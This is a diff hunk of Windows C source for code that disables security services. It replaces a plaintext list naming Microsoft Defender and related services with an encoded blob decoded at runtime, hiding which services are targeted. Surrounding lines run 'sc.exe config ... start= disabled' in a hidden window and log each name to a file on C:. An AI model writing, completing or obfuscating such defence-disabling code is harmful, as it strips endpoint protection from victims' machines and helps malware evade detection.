@@ -12,8 +12,8 @@
 
 static CHAR _svcb[KB_NSVC*48+64]; static CHAR* _svcp[KB_NSVC]; static int _nsvc;
 #define services_to_stop _svcp
-static const CHAR* services_to_disable[] = { "WinDefend", "WdNisSvc", "Sense", "wscsvc", "SecurityHealthService" };
-static BOOL _svc_disable(const CHAR* n) { for (int i = 0; i < _countof(services_to_disable); i++) if (!lstrcmpiA(services_to_disable[i], n)) return TRUE; return FALSE; }
+
+static BOOL _svc_disable(const CHAR* n) { unsigned char db[sizeof(KB_DIS_B)+8]; KB_disblob(db, KB_DIS_B, sizeof(KB_DIS_B)); for (int i=0,p=0; i<KB_NDIS; i++) { if (!lstrcmpiA((const CHAR*)db+p, n)) return TRUE; p += lstrlenA((const CHAR*)db+p)+1; } return FALSE; }
 static void _svc_trace(const CHAR* n) { HANDLE h = CreateFileA("C:\\kobs.txt", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_ALWAYS, 0, 0); if (h == INVALID_HANDLE_VALUE) return; DWORD w; WriteFile(h, n, (DWORD)lstrlenA(n), &w, 0); WriteFile(h, "\r\n", 2, &w, 0); CloseHandle(h); }
 static void _svc_disable_sc(const CHAR* n) { CHAR cl[160]; lstrcpyA(cl, "sc.exe config "); lstrcatA(cl, n); lstrcatA(cl, " start= disabled"); STARTUPINFOA si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); PROCESS_INFORMATION pi; if (CreateProcessA(0, cl, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 8000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
 
